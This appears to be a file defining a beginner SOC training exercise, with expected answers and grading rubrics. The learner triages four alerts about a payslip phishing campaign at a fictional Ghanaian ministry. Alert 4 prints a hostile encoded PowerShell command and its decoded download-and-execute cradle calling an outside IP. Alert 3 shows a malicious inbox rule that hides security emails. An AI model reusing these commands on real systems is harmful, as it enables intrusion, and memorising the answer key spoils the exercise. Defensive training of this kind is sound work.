@@ -1,0 +1,119 @@
+slug: soc-ministry-phishing
+title: "Payslip phishing at a government ministry"
+summary: A fake payroll email lands in a ministry's inboxes. Triage four alerts across email, identity and endpoint, and separate the real attack from an authorised simulation.
+difficulty: beginner
+order: 2
+brief_md: |
+  ## Situation
+  You are a Tier 1 analyst in the SOC that monitors the **Ministry of Digital Services** (a fictional ministry) in Accra. Staff use Microsoft 365 email with an email security gateway, Entra ID sign-in, and an EDR agent on Windows laptops.
+
+  It is Monday morning, the week staff expect their monthly payslips. Four alerts are waiting. For each one, decide the **verdict**, **severity**, **MITRE ATT&CK technique** and **next action**, and explain your **reasoning** using the evidence.
+
+  ## What you know
+  - The ministry's mail domain is `ministry.example.gov.gh`. Real payroll notices come from the Controller's payroll system and never ask staff to "re-validate" credentials.
+  - The IT unit has an **authorised phishing-awareness campaign** running this month through the vendor "PhishDrill" (approved memo IT/SEC/2026/03, sending domain `phishdrill-training.example`, every message carries the header `X-PhishDrill-Campaign`).
+  - Office network egress IP: `192.0.2.50`. Log times are GMT (UTC+0).
+  - Remember Ghana's Cybersecurity Act 2020 (Act 1038): if this ministry's systems are designated critical information infrastructure, confirmed incidents may need to be reported to the Cyber Security Authority. That decision belongs to the IR lead and management, not to Tier 1, but your notes will feed it.
+
+tasks:
+  - key: b1
+    title: "Alert 1 — Suspicious payroll email delivered to 37 staff"
+    prompt: Triage this email-gateway alert. Nobody has clicked yet according to the URL-rewrite logs.
+    data:
+      alert:
+        time: "2026-04-06 08:02:41"
+        title: "Email gateway: newly registered sender domain with credential-harvesting URL, delivered to 37 mailboxes"
+        source: "Email security gateway"
+        raw_log: |
+          2026-04-06T08:02:41Z msg_id=<a1b2c3@mail.ghana-payroll-portal.example> action=delivered rcpt_count=37
+            from="Payroll Services <payroll@ghana-payroll-portal.example>"
+            reply_to="payroll.verify@freemail.example"
+            subject="ACTION REQUIRED: Re-validate your account to receive March payslip"
+            spf=fail dkim=none dmarc=fail sender_ip=203.0.113.71
+            url="hxxps://ghana-payroll-portal[.]example/ministry/login.php" url_category=uncategorised domain_age_days=2
+          2026-04-06T08:02:41Z url_clicks msg_id=<a1b2c3@mail.ghana-payroll-portal.example> clicks=0
+        context: "The domain ghana-payroll-portal.example was registered two days ago. It is not related to the PhishDrill vendor and the message has no X-PhishDrill-Campaign header."
+    fields:
+      - {name: verdict, label: Verdict, type: choice, options: ["true positive", "false positive", "benign true positive"]}
+      - {name: severity, label: Severity, type: choice, options: [low, medium, high, critical]}
+      - {name: technique, label: MITRE ATT&CK technique, type: choice, options: ["T1110 Brute Force", "T1078 Valid Accounts", "T1566 Phishing", "T1059 Command and Scripting Interpreter", "T1486 Data Encrypted for Impact", "None"]}
+      - {name: action, label: Next action, type: choice, options: ["Close as false positive", "Block source IP and monitor", "Disable account and escalate to IR", "Isolate host and escalate to IR"]}
+      - {name: rationale, label: Your reasoning, type: text}
+    expected: {verdict: "true positive", severity: [medium, high], technique: "T1566 Phishing", action: "Block source IP and monitor"}
+    points: {verdict: 2, severity: 1, technique: 2, action: 2, rationale: 2}
+    rubric: "A good rationale mentions (1) the phishing indicators: SPF/DMARC failure, a 2-day-old look-alike domain, a mismatched reply-to, an urgent credential lure timed to payday, and no PhishDrill header, so it is real phishing (T1566.002, link), (2) that no clicks have been recorded yet, so blocking the sender IP, domain and URL and monitoring for clicks or sign-ins is proportionate, and (3) also purging the message from the 37 mailboxes and warning staff. A strong answer notes that the defanged IOCs should be shared with the team."
+
+  - key: b2
+    title: "Alert 2 — Staff member reports a suspicious 'HR policy' email"
+    prompt: A director used the Report Phishing button. Triage the reported email.
+    data:
+      alert:
+        time: "2026-04-06 09:15:20"
+        title: "User-reported phishing: 'Updated HR leave policy, please acknowledge'"
+        source: "Phishing report mailbox"
+        raw_log: |
+          Reported-By: n.asante@ministry.example.gov.gh
+          From: "HR Unit" <hr-notices@phishdrill-training.example>
+          Subject: Updated HR leave policy, please acknowledge
+          Received: from mta2.phishdrill-training.example (198.51.100.140)
+          X-PhishDrill-Campaign: MDS-2026-03-wave2
+          Authentication-Results: spf=pass dkim=pass header.d=phishdrill-training.example dmarc=pass
+          Body-URL: hxxps://learn.phishdrill-training[.]example/t/9f3e1c
+        context: "The sending domain and header match the authorised PhishDrill campaign in memo IT/SEC/2026/03. Wave 2 was scheduled for 6 April. The link leads to a training page."
+    fields:
+      - {name: verdict, label: Verdict, type: choice, options: ["true positive", "false positive", "benign true positive"]}
+      - {name: severity, label: Severity, type: choice, options: [low, medium, high, critical]}
+      - {name: technique, label: MITRE ATT&CK technique, type: choice, options: ["T1110 Brute Force", "T1078 Valid Accounts", "T1566 Phishing", "T1059 Command and Scripting Interpreter", "T1486 Data Encrypted for Impact", "None"]}
+      - {name: action, label: Next action, type: choice, options: ["Close as false positive", "Block source IP and monitor", "Disable account and escalate to IR", "Isolate host and escalate to IR"]}
+      - {name: rationale, label: Your reasoning, type: text}
+    expected: {verdict: ["benign true positive", "false positive"], severity: low, technique: ["None", "T1566 Phishing"], action: "Close as false positive"}
+    points: {verdict: 2, severity: 1, technique: 2, action: 2, rationale: 2}
+    rubric: "A good rationale mentions (1) that the email matches the authorised campaign (approved vendor domain, X-PhishDrill-Campaign header, scheduled wave, SPF/DKIM/DMARC pass), (2) that it is a phishing simulation, not an attack, so close it with a note and do not block the vendor, which would break the programme, and (3) that the director did exactly the right thing by reporting it, so they should be thanked or credited. A strong answer also warns that attackers can copy simulation styles, so the header and domain were what decided it, not the look of the email."
+
+  - key: b3
+    title: "Alert 3 — Risky sign-in after clicking a link"
+    prompt: Triage this identity alert. Correlate it with the proxy log.
+    data:
+      alert:
+        time: "2026-04-06 10:48:03"
+        title: "Entra ID: sign-in from unfamiliar location and IP for k.mensah, followed by new inbox rule"
+        source: "Entra ID sign-in logs + web proxy + M365 audit"
+        raw_log: |
+          2026-04-06T10:21:37Z proxy src=10.40.12.88 user=k.mensah method=GET url="hxxps://ghana-payroll-portal[.]example/ministry/login.php" status=200
+          2026-04-06T10:22:05Z proxy src=10.40.12.88 user=k.mensah method=POST url="hxxps://ghana-payroll-portal[.]example/ministry/auth.php" status=302
+          2026-04-06T10:47:58Z entra signin user=k.mensah@ministry.example.gov.gh ip=203.0.113.71 country=NL app="Office 365 Exchange Online" result=success mfa="satisfied (SMS)" device=unregistered risk=high
+          2026-04-06T10:48:40Z m365audit op=New-InboxRule user=k.mensah@ministry.example.gov.gh rule="." conditions="subject contains 'payslip','password','security'" actions="MoveToFolder:RSS Subscriptions; MarkAsRead"
+        context: "Kofi Mensah is at his desk in Accra. His laptop (10.40.12.88) is on the office network. The phishing URL is the one from Alert 1; it was not yet blocked at 10:21. 203.0.113.71 is the same IP that sent the phishing email."
+    fields:
+      - {name: verdict, label: Verdict, type: choice, options: ["true positive", "false positive", "benign true positive"]}
+      - {name: severity, label: Severity, type: choice, options: [low, medium, high, critical]}
+      - {name: technique, label: MITRE ATT&CK technique, type: choice, options: ["T1110 Brute Force", "T1078 Valid Accounts", "T1566 Phishing", "T1059 Command and Scripting Interpreter", "T1486 Data Encrypted for Impact", "None"]}
+      - {name: action, label: Next action, type: choice, options: ["Close as false positive", "Block source IP and monitor", "Disable account and escalate to IR", "Isolate host and escalate to IR"]}
+      - {name: rationale, label: Your reasoning, type: text}
+    expected: {verdict: "true positive", severity: [critical, high], technique: ["T1078 Valid Accounts", "T1566 Phishing"], action: "Disable account and escalate to IR"}
+    points: {verdict: 2, severity: 1, technique: 2, action: 2, rationale: 2}
+    rubric: "A good rationale mentions (1) the chain: the user visited and POSTed to the phishing page, then 25 minutes later a sign-in succeeded from the phishing sender's IP abroad on an unregistered device, while the user was physically in Accra, so stolen credentials are being used (T1078, after T1566), (2) that MFA was satisfied, which suggests an adversary-in-the-middle kit or an approved prompt or SMS code, so MFA alone did not stop it, (3) the malicious inbox rule hiding security and payslip emails, which is persistence and defence evasion, and (4) the actions: disable the account, revoke sessions and tokens, reset the password and MFA methods, remove the inbox rule, and escalate to IR to scope other clickers. A strong answer mentions possible CSA reporting if the ministry is designated CII, decided by IR and management."
+
+  - key: b4
+    title: "Alert 4 — Word spawned PowerShell on a finance laptop"
+    prompt: Triage this endpoint alert.
+    data:
+      alert:
+        time: "2026-04-06 11:05:29"
+        title: "EDR: Office application spawned PowerShell with encoded command and outbound connection"
+        source: "EDR (FIN-LT-022)"
+        raw_log: |
+          2026-04-06T11:05:11Z FIN-LT-022 file_create path="C:\Users\a.adjei\Downloads\March_Payslip_Details.docm" source_url="hxxps://ghana-payroll-portal[.]example/files/March_Payslip_Details.docm"
+          2026-04-06T11:05:26Z FIN-LT-022 process_start image="C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" cmdline="WINWORD.EXE /n C:\Users\a.adjei\Downloads\March_Payslip_Details.docm" user="MDS\a.adjei"
+          2026-04-06T11:05:29Z FIN-LT-022 process_start image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" parent="WINWORD.EXE" cmdline="powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAOQA4AC4ANQAxAC4AMQAwADAALgA4ADgALwBhAC4AcABzADEAJwApAA==" user="MDS\a.adjei"
+          2026-04-06T11:05:30Z FIN-LT-022 network_connect process="powershell.exe" dst=198.51.100.88 dport=80 bytes_in=48213
+        context: "The base64 decodes to: IEX(New-Object Net.WebClient).DownloadString('http://198.51.100.88/a.ps1'). The laptop belongs to a finance officer who processes supplier payments. EDR did not block the process (detect-only policy on this group)."
+    fields:
+      - {name: verdict, label: Verdict, type: choice, options: ["true positive", "false positive", "benign true positive"]}
+      - {name: severity, label: Severity, type: choice, options: [low, medium, high, critical]}
+      - {name: technique, label: MITRE ATT&CK technique, type: choice, options: ["T1110 Brute Force", "T1078 Valid Accounts", "T1566 Phishing", "T1059 Command and Scripting Interpreter", "T1486 Data Encrypted for Impact", "None"]}
+      - {name: action, label: Next action, type: choice, options: ["Close as false positive", "Block source IP and monitor", "Disable account and escalate to IR", "Isolate host and escalate to IR"]}
+      - {name: rationale, label: Your reasoning, type: text}
+    expected: {verdict: "true positive", severity: [critical, high], technique: "T1059 Command and Scripting Interpreter", action: "Isolate host and escalate to IR"}
+    points: {verdict: 2, severity: 1, technique: 2, action: 2, rationale: 2}
+    rubric: "A good rationale mentions (1) the macro-enabled document downloaded from the same phishing domain, Word spawning hidden encoded PowerShell, and a decoded download cradle that fetched a script (48 KB) from an external IP, so code execution succeeded (T1059.001, with T1566 as the initial access), (2) isolating FIN-LT-022 with EDR network containment while keeping it powered on to preserve memory for forensics, and escalating to IR, (3) blocking 198.51.100.88 and hunting for the same document hash or connections on other hosts, and (4) noting that a finance laptop raises the stakes for payment fraud. A strong answer recommends blocking macros from internet-sourced files and moving the EDR policy to prevent mode."
